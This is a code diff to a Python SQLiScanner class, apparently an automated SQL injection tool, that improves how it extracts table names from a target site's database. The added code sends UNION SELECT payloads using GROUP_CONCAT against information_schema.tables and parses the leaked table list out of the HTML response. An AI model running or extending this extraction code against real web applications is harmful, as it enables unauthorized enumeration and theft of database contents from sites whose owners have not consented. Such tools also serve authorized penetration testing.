@@ -434,7 +434,8 @@ class SQLiScanner:
             
             for prefix in prefixes:
                 payload_parts = ['NULL'] * col_count
-                payload_parts[0] = 'table_name'
+                # Use GROUP_CONCAT for better extraction
+                payload_parts[0] = "GROUP_CONCAT(table_name SEPARATOR '|||')"
                 payload_str = ','.join(payload_parts)
                 
                 payload = f"{prefix} UNION SELECT {payload_str} FROM information_schema.tables WHERE table_schema='{db_encoded}'"
@@ -442,23 +443,22 @@ class SQLiScanner:
                 response = self.session.get(test_url, timeout=self.timeout)
                 
                 if response.status_code == 200:
-                    text = re.sub(r'<[^>]+>', ' ', response.text)
-                    table_matches = re.findall(r'\b([a-zA-Z][a-zA-Z0-9_]{2,64})\b', text)
-                    
-                    html_keywords = ['doctype', 'html', 'head', 'body', 'meta', 'charset', 'utf', 'title', 'script', 'style', 'link', 'href']
-                    seen = set()
-                    
-                    for match in table_matches:
-                        if match.lower() not in html_keywords and match not in seen:
-                            tables.append(match)
-                            seen.add(match)
-                            if len(tables) >= 20:
-                                break
-                    
-                    if tables:
-                        break
+                    if '|||' in response.text:
+                        parts = response.text.split('|||')
+                        
+                        for part in parts:
+                            clean = re.sub(r'<[^>]+>', '', part)
+                            table_match = re.search(r'\b([a-zA-Z][a-zA-Z0-9_]{1,64})\b', clean)
+                            if table_match:
+                                table_name = table_match.group(1)
+                                if len(table_name) > 2 and table_name not in tables:
+                                    tables.append(table_name)
+                        
+                        if tables:
+                            logger.info(f"    [+] Extracted {len(tables)} tables from '{database}'")
+                            break
             
-            return tables
+            return tables[:20]
         except Exception as e:
             logger.error(f"Table extraction error: {e}")
             return []
